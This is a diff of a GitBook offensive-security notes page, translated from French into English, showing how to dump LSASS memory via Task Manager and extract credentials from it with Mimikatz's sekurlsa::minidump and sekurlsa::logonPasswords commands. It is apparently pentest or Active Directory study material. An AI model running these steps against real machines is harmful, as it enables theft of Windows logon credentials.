@@ -1,34 +1,54 @@
 ---
+description: >-
+  Active Directory security notes for Extracting LSASS via Task Manager, covering enumeration, Kerberos, credentials, ACL abuse, lateral movement, exploitation workflow, and validation steps.
 icon: key
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
 
-# Extraction de LSASS via le gestionnaire des tâches
+# Extracting LSASS via Task Manager
 
-### Création du dump
+### Creation of the dump
 
-Dans Windows :
+In Windows:
 
 ```bash
-Gestionnaire des tâches → Détails → lsass.exe → Créer un fichier de vidage
+Task Manager -> Details -> lsass.exe -> Create dump file
 ```
 
 <figure><img src="../../.gitbook/assets/image (3300).png" alt=""><figcaption></figcaption></figure>
 
-Le fichier est généralement créé dans :
+The file is usually created in:
 
 * C:\Users\user1\AppData\Local\Temp
 
 <figure><img src="../../.gitbook/assets/image (3301).png" alt="" width="481"><figcaption></figcaption></figure>
 
-### Analyse du dump avec Mimikatz
+### Analysis you dump with Mimikatz
 
-On lance :
+Run:
 
 ```powershell
 .\mimikatz.exe
 ```
 
-Puis on charge le dump :
+Then we load the dump:
 
 ```bash
 sekurlsa::minidump C:\Users\user1\AppData\Local\Temp\lsass.DMP
@@ -36,6 +56,6 @@ sekurlsa::minidump C:\Users\user1\AppData\Local\Temp\lsass.DMP
 sekurlsa::logonPasswords
 ```
 
-Cela permet d’analyser les informations présentes dans le dump mémoire.
+This allows the information present in the memory dump to be analyzed.
 
 <figure><img src="../../.gitbook/assets/image (3302).png" alt=""><figcaption></figcaption></figure>
